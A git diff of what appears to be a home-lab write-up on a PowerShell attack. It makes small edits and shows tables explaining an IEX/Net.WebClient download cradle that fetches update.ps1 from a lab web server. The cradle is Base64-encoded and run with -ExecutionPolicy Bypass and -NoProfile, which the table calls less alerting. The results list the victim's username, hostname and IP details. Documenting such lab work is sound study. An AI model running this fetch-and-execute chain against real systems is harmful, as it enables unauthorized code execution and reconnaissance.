@@ -75,7 +75,7 @@ echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:808
 | Script | What it does |
 | :--- | :--- |
 | `IEX (New-Object Net.WebClient)` | "Invoke-Expression"; runs whatever text comes back from the download. `New-Object Net.WebClient` creates a .NET object which can make HTTP requests. |
-| `DownloadString('http://192.168.20.12:8080/update.ps1')` | Pulls the script (`updates.ps1`) over HTTP from the web server without without having to save it to disk |
+| `DownloadString('http://192.168.20.12:8080/update.ps1')` | Pulls the script (`updates.ps1`) over HTTP from the web server without having to save it to disk |
 | `iconv -t UTF-16LE` \| `base64 -w 0` | Encodes the command with UTF-16LE, then to Base64 (to turn into ASCII text). `-w 0` disables line wrapping to make the encoded text one unbroken string |
 
 <br>
@@ -121,7 +121,7 @@ powershell.exe -NoProfile -ExecutionPolicy Bypass -NoExit -EncodedCommand <Encod
 | Script | What it does |
 | :--- | :--- |
 |  `powershell.exe` | Starts powershell executable within Command Prompt|
-| `-NoProfile | Faster and less alerting way to run an executable since it doesn't load regular PowerShell profile scripts and settings |
+| `-NoProfile` | Faster and less alerting way to run an executable since it doesn't load regular PowerShell profile scripts and settings |
 | `ExecutionPolicy Bypass` | Bypasses PowerShell's execution policy **only for this one script** (Does **not** turn the policy off) |
 | `-EncodedCommand` | In order to run the Base64 encoded command instead of running the normal plain text command
 * Should run the `updates.ps1` script, which would output the account username, the computer's name, and network information (IPs, subnets, gateways) of the victim's machine.
@@ -131,7 +131,7 @@ powershell.exe -NoProfile -ExecutionPolicy Bypass -NoExit -EncodedCommand <Encod
 **Results:**
 ![Remote Window Command Prompt Executable](../images/cmdline-final-attack.png)
 * Displays the computer name: `DESKTOP-JME75AT`     
-* Displays Account Username: `test`
+* Displays Account Username: `trant`
 * Displays Network Configuration:
     * IPv6 Address: `fe80::23d:be12:f89f:4a47%4`
     * IPv4 Address: `192.168.20.13`
